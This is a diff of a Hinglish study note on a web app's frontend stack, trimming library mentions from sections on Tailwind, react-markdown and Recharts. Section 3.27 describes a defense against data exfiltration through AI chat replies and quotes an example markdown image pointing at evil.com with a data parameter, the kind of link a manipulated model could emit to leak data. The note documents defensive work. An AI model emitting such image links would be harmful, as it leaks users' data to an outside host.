@@ -181,22 +181,17 @@ START -> llm --(tool calls)--> tools --(steps < 6)--> llm
 
 `BrowserRouter` + nested routes: `MainLayout` ek layout route hai (sidebar) jiske andar pages render hote hain (`<Outlet/>` pattern). Unknown path -> `/dashboard` redirect.
 
-## 3.26 Tailwind CSS 3, Radix UI, cva, clsx, tailwind-merge
+## 3.26 Tailwind CSS 3
 
 - **Tailwind:** utility classes (`p-4 text-sm`) se styling.
-- **Radix UI:** accessible unstyled primitives (dialog, select, tabs, checkbox, avatar).
-- **class-variance-authority (cva):** component variants (button sizes/colors).
-- **clsx + tailwind-merge:** `utils/cn.js` - classes jodna aur conflicting Tailwind classes merge karna. Yeh "shadcn/ui" pattern hai.
 
 ## 3.27 react-markdown
 
-AI replies markdown mein aate hain (bold amounts). `ChatPage.jsx` mein custom components: `img: () => null` (images render hi nahi) aur `a` ko plain text jaisa - **exfiltration defense** (malicious image URL `![x](https://evil.com/?data=...)` browser automatically load kar leta). `rehype-raw` installed hai par use nahi - raw HTML render nahi hota (good).
+AI replies markdown mein aate hain (bold amounts). `ChatPage.jsx` mein custom components: `img: () => null` (images render hi nahi) aur `a` ko plain text jaisa - **exfiltration defense** (malicious image URL `![x](https://evil.com/?data=...)` browser automatically load kar leta). Raw HTML render nahi hota (good).
 
-## 3.28 Recharts and other UI libs
+## 3.28 Recharts
 
 - **Recharts:** AI Ops page (`AIOpsPage.jsx`) charts.
-- **sonner:** toast notifications. **lucide-react / heroicons:** icons. **date-fns:** dates.
-- **Installed but unused in src:** chart.js, react-chartjs-2, framer-motion, @tanstack/react-table, rehype-raw. Interview mein bolo: "cleanup pending - bundle size kam hoga".
 
 ## 3.29 Browser APIs
 
